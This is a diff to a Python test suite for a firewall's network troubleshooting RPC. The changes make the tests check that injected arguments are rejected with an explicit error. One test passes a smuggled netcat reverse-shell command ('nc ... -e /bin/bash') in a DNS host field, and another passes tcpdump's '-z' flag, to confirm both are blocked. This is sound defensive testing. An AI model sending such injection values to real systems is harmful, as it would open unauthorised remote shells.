@@ -15,6 +15,7 @@ import json
 import fnmatch
 
 from pathlib import Path
+from jsonrpc.proxy import JSONRPCException
 
 from tests.common import NGFWTestCase
 import runtests.test_registry as test_registry
@@ -88,6 +89,10 @@ EXPECTED = {
 def get_iface():
     return global_functions.uvmContext.networkManager().getNetworkSettings()["interfaces"]["list"][0]["symbolicDev"]
 
+def troubleshooting_rpc_error_text(exception):
+    rpc_error = getattr(exception, "error", None)
+    return json.dumps(rpc_error, sort_keys=True) if rpc_error is not None else str(exception)
+
 def run_exploit_test(command, base_args, key):
     failures = []
 
@@ -95,15 +100,21 @@ def run_exploit_test(command, base_args, key):
         modified = copy.deepcopy(base_args)
         modified[key] = exploit
 
-        result = global_functions.uvmContext.networkManager().runTroubleshooting(command, modified)
-        time.sleep(3)
-
         try:
-            assert result is None, (
-                f"Exploit succeeded for {command}, key={key}, exploit={exploit}"
-            )
-        except AssertionError as e:
-            failures.append(str(e))
+            result = global_functions.uvmContext.networkManager().runTroubleshooting(command, modified)
+        except JSONRPCException as e:
+            expected_error = f"Invalid arguments for troubleshooting command {command}"
+            if expected_error not in troubleshooting_rpc_error_text(e):
+                failures.append(f"Unexpected RPC error for {command}, key={key}: {e.error}")
+            continue
+        except Exception as e:
+            failures.append(f"Unexpected error type for {command}, key={key}: {e}")
+            continue
+
+        if result is None:
+            failures.append(f"Invalid input returned null instead of an RPC error for {command}, key={key}")
+        else:
+            failures.append(f"Exploit succeeded for {command}, key={key}, exploit={exploit}")
 
     # After looping all exploits, fail once if anything failed
     if failures:
@@ -604,8 +615,12 @@ def get_troubleshooting_output(command=None, arguments={}):
     output_reader = None
     try:
         output_reader = global_functions.uvmContext.networkManager().runTroubleshooting(command, arguments)
-    except:
-        assert False, "could not run command"
+    except JSONRPCException as e:
+        expected_error = f"Invalid arguments for troubleshooting command {command}"
+        assert expected_error in troubleshooting_rpc_error_text(e), (
+            f"Unexpected RPC error for {command}: {e.error}"
+        )
+        return "runTroubleshooting returned None (likely blocked or errored)"
 
 
     if output_reader is None:
@@ -3048,9 +3063,11 @@ server=dynupdate.no-ip.com
         Verify argument exploit is not possible in runTroubleshooting functionality
         """
         # runTroubleshooting using arguments matching suspicious characters
-        execResult = global_functions.uvmContext.networkManager().runTroubleshooting("DNS", { "HOST": "1&nc 192.168.56.129:3333 -e /bin/bash" })
-        time.sleep(3)
-        assert(execResult == None)
+        with pytest.raises(JSONRPCException) as error:
+            global_functions.uvmContext.networkManager().runTroubleshooting(
+                "DNS", { "HOST": "1&nc 192.168.56.129:3333 -e /bin/bash" }
+            )
+        assert "Invalid arguments for troubleshooting command DNS" in troubleshooting_rpc_error_text(error.value)
 
         # runTroubleshooting using valid arguments
         execResult = global_functions.uvmContext.networkManager().runTroubleshooting("DNS", { "HOST": "amazon.com" })
@@ -3269,9 +3286,9 @@ server=dynupdate.no-ip.com
         }
         run_valid_test("TRACE", base_args)
 
-    def test_821_runts_TRACE_vue_argument_alias_and_blank_interface(self):
+    def test_821_runts_TRACE_canonical_argument_and_blank_interface(self):
         """
-        Verify the Vue tcpdump argument key is normalized and an unused
+        Verify the canonical tcpdump argument key is accepted and an unused
         blank interface is accepted in advanced mode.
         """
         args = {
@@ -3280,8 +3297,8 @@ server=dynupdate.no-ip.com
             "HOST": "any",
             "HOST_PORT": "",
             "INTERFACE": "",
-            "FILENAME": "test-vue-alias.pcap",
-            "TCPDUMP_ARGUMENTS": "-n -s 23456",
+            "FILENAME": "test-canonical-args.pcap",
+            "TRACE_ARGUMENTS": "-n -s 23456",
         }
         run_valid_test("TRACE", args)
 
@@ -3300,12 +3317,13 @@ server=dynupdate.no-ip.com
             "TRACE_ARGUMENTS": "-n -s 23456",
             "TCPDUMP_ARGUMENTS": "-n -s 23456",
         }
-        result = global_functions.uvmContext.networkManager().runTroubleshooting("TRACE", args)
-        assert result is None, "duplicate TRACE_ARGUMENTS alias should be rejected"
+        with pytest.raises(JSONRPCException) as error:
+            global_functions.uvmContext.networkManager().runTroubleshooting("TRACE", args)
+        assert "Duplicate argument in troubleshooting request for TRACE" in troubleshooting_rpc_error_text(error.value)
 
-    def test_823_runts_TRACE_vue_argument_alias_blocks_exploits(self):
+    def test_823_runts_TRACE_legacy_argument_alias_blocks_exploits(self):
         """
-        Verify the Vue argument alias receives the same security validation
+        Verify the legacy argument alias receives the same security validation
         as TRACE_ARGUMENTS.
         """
         base_args = {
@@ -3317,6 +3335,33 @@ server=dynupdate.no-ip.com
             "MODE": "advanced"
         }
         run_exploit_test("TRACE", base_args, "TCPDUMP_ARGUMENTS")
+
+    def test_824_runts_TRACE_legacy_argument_alias_valid(self):
+        """
+        Keep compatibility for callers still using the former Vue argument key.
+        """
+        args = {
+            "TIMEOUT": "5",
+            "MODE": "advanced",
+            "FILENAME": "test-legacy-alias.pcap",
+            "TCPDUMP_ARGUMENTS": "-n -s 23456",
+        }
+        run_valid_test("TRACE", args)
+
+    def test_825_runts_TRACE_legacy_alias_forbidden_tcpdump_flag_rejected(self):
+        """
+        Verify the legacy alias reaches tcpdump flag validation, not just the
+        general argument allowlist.
+        """
+        args = {
+            "TIMEOUT": "5",
+            "MODE": "advanced",
+            "FILENAME": "test-legacy-alias.pcap",
+            "TCPDUMP_ARGUMENTS": "-n -z",
+        }
+        with pytest.raises(JSONRPCException) as error:
+            global_functions.uvmContext.networkManager().runTroubleshooting("TRACE", args)
+        assert "Invalid arguments for troubleshooting command TRACE" in troubleshooting_rpc_error_text(error.value)
 
     def test_081_static_route_nexthop_injection_blocked(self):
         """
